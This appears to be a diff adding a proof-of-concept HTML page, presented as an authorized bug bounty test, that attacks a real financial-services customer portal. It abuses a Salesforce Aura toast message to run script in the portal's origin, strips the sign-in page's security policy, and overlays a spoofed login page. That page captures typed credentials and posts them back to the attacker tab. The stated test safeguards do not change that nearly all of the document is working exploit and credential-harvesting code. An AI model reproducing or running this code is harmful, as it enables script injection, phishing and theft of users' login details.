@@ -1,0 +1,81 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>Another website (test 1277 v5)</title></head>
+<body style="font:16px sans-serif;margin:2em">
+<h2>Another website (security test 1277, v5)</h2>
+<p>Authorized bug bounty test. The button opens a page on my.earlywarning.com and posts it a message. Use made-up values only. Nothing is stored or sent to a server: what arrives is shown in this tab only. The script blocks every request to the sign-in provider and every form submit, so no login is sent.</p>
+<p>This page's origin: <b id="o"></b></p>
+<p><button id="go" style="font-size:20px">Open the customer portal</button> <span id="s"></span></p>
+<h3>Received from the other tab</h3>
+<table border="1" cellpadding="6" id="t"><tr><th>origin (set by the browser)<th>field<th>type<th>value</tr></table>
+<script>
+var $ = function (i) { return document.getElementById(i); };
+$("o").textContent = location.origin;
+var T = "https://my.earlywarning.com/reseller/s/sfsites/aura?aura.tag=siteforce:communityApp&aura.deftype=APPLICATION&authenticated=false&brandingSetId=ddd81136-b2ae-4bc5-8a59-a3aad1301fee&formFactor=LARGE&isHybrid=false&language=en_US&pageId=4529cd7d-e150-4d53-ab93-586ec498915e&publishedChangelistNum=41&schema=Published&themeLayoutType=Login&uds=true&viewType=Published";
+
+// Runs in the origin https://my.earlywarning.com as soon as the notice is drawn. No click on that page.
+function payload() {
+  if (window.__t1277) return; window.__t1277 = 1;
+  var page = "/customer/signin";
+  opener.postMessage({field: "script runs in", type: "", value: document.domain}, "*");
+  alert(document.domain);
+
+  // Runs inside the real sign-in page, before the page's own scripts.
+  function hook() {
+    window.addEventListener("input", function (e) {
+      var i = e.composedPath()[0];
+      top.opener.postMessage({field: i.name || i.type, type: i.type, value: i.value}, "*");
+    }, true);
+    // The page asks the sign-in provider about the email before it shows the password field.
+    // Answer locally, so the provider is never contacted.
+    var real = window.fetch;
+    window.fetch = function (u) {
+      u = String(u && u.url || u);
+      if (!/\/\.well-known\/webfinger/.test(u)) return real.apply(this, arguments);
+      top.opener.postMessage({field: "lookup answered by the script", type: "", value: u}, "*");
+      return Promise.resolve(new Response('{"subject":"x","links":[{"rel":"okta:idp","href":"","properties":{"okta:idp:type":"OKTA"}}]}',
+        {status: 200, headers: {"content-type": "application/json"}}));
+    };
+  }
+  // Test safety: only my.earlywarning.com and the public widget files can load, no form can be sent,
+  // and the frame can't move to another site.
+  var csp = "default-src 'self' 'unsafe-inline' 'unsafe-eval' data: blob: https://global.oktacdn.com; form-action 'none'";
+  var m = document.createElement("meta");
+  m.httpEquiv = "Content-Security-Policy"; m.content = "frame-src 'self'; form-action 'none'";
+  document.head.appendChild(m);
+
+  fetch(page).then(function (r) { return r.text(); }).then(function (h) {
+    h = h.replace(/<meta http-equiv="Content-Security-Policy"[^>]*>/i, "")
+         .replace(/<head>/i, function (m) { return m + '<meta http-equiv="Content-Security-Policy" content="' + csp + '"><script>(' + hook + ')()<\/script>'; });
+    history.replaceState(null, "", page);
+    setInterval(function () { if (location.pathname !== page) history.replaceState(null, "", page); }, 300);
+    var f = document.createElement("iframe");
+    f.style.cssText = "position:fixed;top:0;left:0;width:100%;height:100%;border:0;background:#fff;z-index:2147483647";
+    f.src = "/customervforcesite/robots.txt";
+    f.onload = function () {
+      f.onload = null;
+      var d = f.contentDocument;
+      d.open(); f.contentWindow.history.replaceState(null, "", page); d.write(h); d.close();
+      document.title = "Sign in";
+    };
+    document.documentElement.appendChild(f);
+  });
+}
+var P = {event: "force:showToast", arguments: {message: "Test notice 1277.", mode: "sticky", messageTemplate: "Test notice 1277 {0}",
+  messageTemplateData: [{exprType: "FUNCTION", byValue: false, args: [], code: "((" + payload + ")(),function(){return {label:'ok'}})"}]}};
+var w, t, n = 0, rows = {};
+addEventListener("message", function (e) {
+  if (!w || e.source !== w || !e.data || !e.data.field) return;
+  clearInterval(t);
+  var k = e.origin + e.data.field, r = rows[k];
+  if (!r) { r = rows[k] = $("t").insertRow(); for (var i = 0; i < 4; i++) r.insertCell(); }
+  [e.origin, e.data.field, e.data.type, e.data.value].forEach(function (v, i) { r.cells[i].textContent = v; });
+});
+$("go").onclick = function () {
+  w = window.open(T, "_blank"); n = 0; clearInterval(t);
+  t = setInterval(function () {
+    if (++n > 12) { clearInterval(t); return; }
+    w.postMessage(JSON.stringify(P), new URL(T).origin); $("s").textContent = "messages sent: " + n;
+  }, 2500);
+};
+</script>
+</body></html>
